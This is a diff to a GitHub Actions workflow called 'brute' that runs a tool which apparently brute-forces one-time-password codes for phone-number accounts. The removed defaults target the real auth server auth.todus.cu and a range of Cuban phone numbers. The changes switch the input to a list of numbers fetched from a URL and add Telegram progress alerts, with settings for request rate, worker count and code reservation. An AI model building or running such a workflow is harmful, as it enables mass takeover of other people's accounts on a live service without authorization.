@@ -3,14 +3,10 @@ name: brute
 on:
   workflow_dispatch:
     inputs:
-      start:
-        description: 'phone start'
+      url:
+        description: 'URL del TXT con números (uno por línea)'
         required: true
-        default: '5350321500'
-      end:
-        description: 'phone end (inclusive)'
-        required: true
-        default: '5350321600'
+        default: 'https://example.com/phones.txt'
       rate:
         description: 'requests per second'
         required: true
@@ -31,10 +27,18 @@ on:
         description: 'seconds between reserves'
         required: true
         default: '6'
+      tg_min_gap_secs:
+        description: 'min gap between Telegram messages'
+        required: true
+        default: '5'
+      tg_progress_every:
+        description: 'send progress every N OTPs'
+        required: true
+        default: '100000'
       auth:
         description: 'auth base URL'
         required: true
-        default: 'https://auth.todus.cu'
+        default: 'http://127.0.0.1:1'
       timeout_secs:
         description: 'HTTP timeout per request'
         required: true
@@ -78,13 +82,14 @@ jobs:
         run: |
           ulimit -n 1048576 || true
           ./brute \
-            -start ${{ inputs.start }} \
-            -end ${{ inputs.end }} \
+            -url "${{ inputs.url }}" \
             -rate ${{ inputs.rate }} \
             -workers ${{ inputs.workers }} \
             -otp-max ${{ inputs.otp_max }} \
             -ct-ttl ${{ inputs.ct_ttl_secs }}s \
             -reserve-interval ${{ inputs.reserve_interval_secs }}s \
+            -tg-min-gap ${{ inputs.tg_min_gap_secs }}s \
+            -tg-progress-every ${{ inputs.tg_progress_every }} \
             -auth "${{ inputs.auth }}" \
             -timeout-secs ${{ inputs.timeout_secs }} \
             -max-retries ${{ inputs.max_retries }} \
